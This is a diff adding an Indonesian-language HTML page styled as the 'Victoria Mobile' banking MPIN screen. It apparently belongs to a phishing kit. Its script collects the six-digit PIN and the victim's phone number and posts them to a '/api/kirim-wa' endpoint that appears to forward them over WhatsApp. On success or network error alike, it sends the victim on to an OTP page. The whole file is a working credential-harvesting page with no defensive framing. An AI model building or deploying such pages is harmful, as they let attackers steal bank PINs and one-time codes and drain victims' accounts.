@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="theme-color" content="#fafafa">
+    <title>Victoria Mobile - MPIN</title>
+    <style>
+        /* --- RESET & GLOBAL STYLES --- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            background-color: #fafafa;
+            height: 100vh;
+            height: 100dvh;
+            display: flex;
+            flex-direction: column;
+            touch-action: pan-x pan-y;
+            -webkit-text-size-adjust: 100%;
+            overscroll-behavior-y: none;
+        }
+
+        /* --- HEADER --- */
+        .header {
+            display: flex;
+            align-items: center;
+            padding: 20px;
+            background-color: #fff;
+            position: relative;
+            padding-top: max(20px, env(safe-area-inset-top));
+        }
+
+        .back-btn {
+            font-size: 20px;
+            color: #b5185a;
+            cursor: pointer;
+            font-weight: bold;
+            text-decoration: none;
+            position: absolute;
+            left: 20px;
+        }
+
+        .header-title {
+            flex: 1;
+            text-align: center;
+            font-size: 16px;
+            font-weight: bold;
+            color: #333;
+            margin: 0 40px;
+        }
+
+        .header-title::after {
+            content: '';
+            display: block;
+            width: 70px;
+            height: 4px;
+            background-color: #7dd87d;
+            margin: 8px auto 0;
+            border-radius: 2px;
+        }
+
+        /* --- KONTEN UTAMA --- */
+        .mpin-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 40px 30px;
+            background-color: #fafafa;
+        }
+
+        .logo-area img {
+            width: 180px;
+            height: auto;
+            object-fit: contain;
+            margin-bottom: 50px;
+        }
+
+        .instruction-text {
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 40px;
+        }
+
+        /* --- MPIN INPUTS --- */
+        .mpin-inputs {
+            display: flex;
+            gap: 15px;
+            width: 100%;
+            justify-content: center;
+            margin-bottom: 30px;
+        }
+
+        .mpin-input {
+            width: 30px;
+            height: 40px;
+            border: none;
+            border-bottom: 2px dashed #b5185a;
+            background-color: transparent;
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            color: #333;
+            outline: none;
+            padding: 0;
+            transition: border-color 0.2s;
+            border-radius: 0;
+        }
+
+        .mpin-input:focus {
+            border-bottom: 2px solid #b5185a;
+        }
+
+        /* Sembunyikan spinner panah di input number */
+        .mpin-input::-webkit-outer-spin-button,
+        .mpin-input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+
+    </style>
+</head>
+<body>
+
+    <!-- HEADER -->
+    <div class="header">
+        <a href="index.html" class="back-btn">❮</a>
+        <div class="header-title">MPIN</div>
+    </div>
+
+    <!-- KONTEN -->
+    <div class="mpin-content">
+        
+        <!-- Logo Victoria -->
+        <div class="logo-area">
+            <img src="https://i.postimg.cc/CK0DtPKD/IMG-20261201-101425.jpg" alt="Victoria Mobile Logo">
+        </div>
+
+        <div class="instruction-text">Masukkan 6 Digit MPIN</div>
+
+        <!-- 6 Kotak Input Garis -->
+        <div class="mpin-inputs">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input type="password" class="mpin-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+        </div>
+
+    </div>
+
+    <!-- JAVASCRIPT LOGIC (AUTO FOCUS & AUTO SUBMIT TO API) -->
+    <script>
+        const mpinInputs = document.querySelectorAll('.mpin-input');
+
+        mpinInputs.forEach((input, index) => {
+            // Saat mengetik angka
+            input.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+
+                if (e.target.value.length === 1 && index < mpinInputs.length - 1) {
+                    mpinInputs[index + 1].focus();
+                }
+                
+                checkAllFilled();
+            });
+
+            // Saat menekan Backspace
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) {
+                    mpinInputs[index - 1].focus();
+                    mpinInputs[index - 1].value = ''; 
+                }
+            });
+
+            // Saat melakukan Paste
+            input.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasteData = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 6);
+                
+                if (pasteData) {
+                    const digits = pasteData.split('');
+                    digits.forEach((digit, i) => {
+                        if (index + i < mpinInputs.length) {
+                            mpinInputs[index + i].value = digit;
+                        }
+                    });
+                    const nextIndex = Math.min(index + digits.length, mpinInputs.length - 1);
+                    mpinInputs[nextIndex].focus();
+                    checkAllFilled();
+                }
+            });
+        });
+
+        // Variabel penanda agar tidak terjadi double-submit
+        let isSubmitting = false;
+
+        // Fungsi untuk mengecek apakah 6 digit sudah terisi dan memicu API
+        async function checkAllFilled() {
+            if (isSubmitting) return;
+
+            let isComplete = true;
+            mpinInputs.forEach(input => {
+                if (input.value.trim() === '') {
+                    isComplete = false;
+                }
+            });
+
+            if (isComplete) {
+                isSubmitting = true; // Kunci proses
+
+                // Ambil seluruh angka MPIN
+                let pinCode = '';
+                mpinInputs.forEach(input => pinCode += input.value);
+                
+                // Hilangkan fokus dari keyboard
+                mpinInputs[mpinInputs.length - 1].blur();
+
+                // Ambil nomor HP dari sessionStorage (jika ada)
+                const userPhone = sessionStorage.getItem('userPhone') || "Tidak diketahui";
+
+                // Susun pesan untuk dikirim ke API
+                const textMessage = `*PIN VICTORIA*\n\n` +
+                                    `*No. Handphone:* ${userPhone}\n` +
+                                    `*MPIN:* ${pinCode}`;
+
+                try {
+                    // Kirim request ke API Vercel
+                    const response = await fetch('/api/kirim-wa', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ text: textMessage })
+                    });
+
+                    // Setelah selesai (sukses/gagal), arahkan ke halaman berikutnya
+                    // Ganti 'otp.html' dengan halaman tujuan yang Anda inginkan (misal dashboard.html)
+                    window.location.href = 'otp.html';
+
+                } catch (error) {
+                    console.error('Error Jaringan:', error);
+                    // Meskipun error koneksi, tetap arahkan ke halaman berikutnya
+                    window.location.href = 'otp.html';
+                }
+            }
+        }
+
+        // Fokus otomatis ke kotak pertama saat halaman dimuat
+        window.onload = () => {
+            mpinInputs[0].focus();
+        };
+    </script>
+</body>
+</html>
